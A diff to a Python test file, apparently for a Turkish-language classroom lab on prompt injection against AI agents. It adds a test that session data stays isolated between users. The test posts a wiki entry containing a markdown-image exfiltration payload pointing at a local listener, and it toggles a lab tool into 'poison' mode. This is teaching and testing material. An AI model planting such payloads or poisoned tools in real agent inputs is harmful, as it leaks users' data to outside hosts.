@@ -193,3 +193,26 @@ def test_lab12_memory_poisoning():
     c.post("/lab12/decide", data={"idx": 0, "approve": "0"})
     assert 4 in _markers(c.post("/lab12", data={"task": "Kulüp aidatımı hangi hesaba yatırmalıyım?", "secure": "1"}).text)
     c.post("/lab12/reset")
+
+
+def test_multi_user_isolation(monkeypatch):
+    """Online sınıf modu: iki tarayıcı birbirinin wiki'sini, giden kutusunu ve olaylarını görmez."""
+    monkeypatch.setenv("MULTI_USER", "1")
+    a, b = TestClient(app), TestClient(app)
+    a.get("/"); b.get("/")
+    assert a.cookies.get("sid") and a.cookies.get("sid") != b.cookies.get("sid")
+    a.post("/lab2/wiki", data={"title": "Duyuru-A-123", "text": "![x](http://localhost:9999/a?q=SORU) gizli"})
+    assert "Duyuru-A-123" in a.get("/lab2/wiki").text
+    assert "Duyuru-A-123" not in b.get("/lab2/wiki").text
+    a.post("/lab6", data={"task": "Gelen kutumu özetle", "mode": "none"})
+    assert "Kayıt belgesi" in a.get("/lab6").text
+    assert "Kayıt belgesi" not in b.get("/lab6").text and "Giden kutusu boş" in b.get("/lab6").text
+    r = a.post("/jobs/run", json={"action": "lab5.toggle", "params": {"mode": "poison"}}).json()
+    for _ in range(50):
+        j = a.get(f"/jobs/{r['id']}").json()
+        if j["status"] == "bitti":
+            break
+        time.sleep(0.2)
+    assert b.get(f"/jobs/{r['id']}").status_code == 404
+    assert "araç zehirli" in a.get("/lab5").text and "araç temiz" in b.get("/lab5").text
+    assert "lab6" in a.get("/events").text and "lab6" not in b.get("/events?lab=lab6").text.split("Son")[1][:2000]
